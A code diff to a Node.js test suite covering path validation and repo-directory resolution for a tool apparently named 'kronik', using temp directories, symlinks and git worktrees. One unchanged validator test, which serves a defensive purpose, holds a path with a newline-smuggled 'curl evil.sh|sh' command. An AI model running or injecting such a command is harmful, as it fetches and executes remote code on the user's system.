@@ -1,6 +1,6 @@
 import { test } from 'node:test';
 import assert from 'node:assert/strict';
-import { mkdtempSync, mkdirSync } from 'node:fs';
+import { mkdtempSync, mkdirSync, symlinkSync } from 'node:fs';
 import { execFileSync } from 'node:child_process';
 import { tmpdir } from 'node:os';
 import { join } from 'node:path';
@@ -119,13 +119,22 @@ test('--repo must be an absolute path with no control characters', () => {
     assert.throws(() => validate({ ref: 'PR 1', repo: '/src/b\ncurl evil.sh|sh' }));
 });
 
-test('repoDir: through the relay, only a directory a pane is in', () => {
-    const panes = [{ cwd: '/src/a' }, { cwd: '/src/b' }];
-    assert.equal(repoDir('/src/b/', { worktree: true, untrusted: true, panes }), '/src/b');
-    assert.equal(repoDir('/src/x/../b', { worktree: false, untrusted: true, panes }), '/src/b');
+test('repoDir: through the relay, only a main checkout a pane is in', () => {
+    const root = mkdtempSync(join(tmpdir(), 'kronik-panes-'));
+    const [a, b] = ['a', 'b'].map((n) => join(root, n));
+    mkdirSync(join(a, '.git'), { recursive: true });
+    mkdirSync(join(b, '.git'), { recursive: true });
+    mkdirSync(join(root, 'plain'));
+    symlinkSync(b, join(root, 'link'));
+    const panes = [{ cwd: a }, { cwd: b }, { cwd: join(root, 'plain') }];
+    assert.equal(repoDir(`${b}/`, { worktree: true, untrusted: true, panes }), b);
+    assert.equal(repoDir(join(root, 'x/../b'), { worktree: false, untrusted: true, panes }), b);
+    assert.equal(repoDir(join(root, 'link'), { worktree: true, untrusted: true, panes }), b);
     // An ancestor of a pane's directory isn't enough: it could be /.
-    assert.throws(() => repoDir('/src', { worktree: false, untrusted: true, panes }), /none is in \/src$/);
-    assert.throws(() => repoDir('/src/c', { worktree: true, untrusted: true, panes }));
+    assert.throws(() => repoDir(root, { worktree: false, untrusted: true, panes }), /none is in/);
+    // A pane at a prompt outside any repo, such as in $HOME, isn't enough either.
+    assert.throws(() => repoDir(join(root, 'plain'), { worktree: false, untrusted: true, panes }), /main checkout/);
+    assert.throws(() => repoDir(join(root, 'c'), { worktree: true, untrusted: true, panes }));
 });
 
 test('repoDir: here, the main checkout of the repo given', () => {
@@ -134,6 +143,13 @@ test('repoDir: here, the main checkout of the repo given', () => {
     mkdirSync(join(repo, 'sub'));
     assert.equal(repoDir(join(repo, 'sub'), { worktree: true, panes: [] }), repo);
     assert.equal(repoDir(join(repo, 'sub'), { worktree: false, panes: [] }), join(repo, 'sub'));
-    assert.throws(() => repoDir(tmpdir(), { worktree: true, panes: [] }), /not in a git checkout/);
-    assert.throws(() => repoDir(join(repo, 'nope'), { worktree: false, panes: [] }), /not a directory/);
+    assert.throws(() => repoDir(tmpdir(), { worktree: true, panes: [] }), /isn't in a git checkout.*not a git repository/);
+    assert.throws(() => repoDir(join(repo, 'nope'), { worktree: false, panes: [] }), /no such directory/);
+    // A linked worktree maps to the checkout it was made from; a submodule is its own.
+    execFileSync('git', ['-C', repo, '-c', 'commit.gpgsign=false', 'commit', '-q', '--allow-empty', '-m', 'x'], { env: { ...process.env, GIT_AUTHOR_NAME: 'x', GIT_AUTHOR_EMAIL: 'x@x', GIT_COMMITTER_NAME: 'x', GIT_COMMITTER_EMAIL: 'x@x' } });
+    execFileSync('git', ['-C', repo, 'worktree', 'add', '-q', join(repo, 'wt')]);
+    assert.equal(repoDir(join(repo, 'wt'), { worktree: true, panes: [] }), repo);
+    const sub = mkdtempSync(join(tmpdir(), 'kronik-sub-'));
+    execFileSync('git', ['init', '--quiet', '--separate-git-dir', join(sub, 'gitdir'), join(sub, 'work')]);
+    assert.equal(repoDir(join(sub, 'work'), { worktree: true, panes: [] }), join(sub, 'work'));
 });
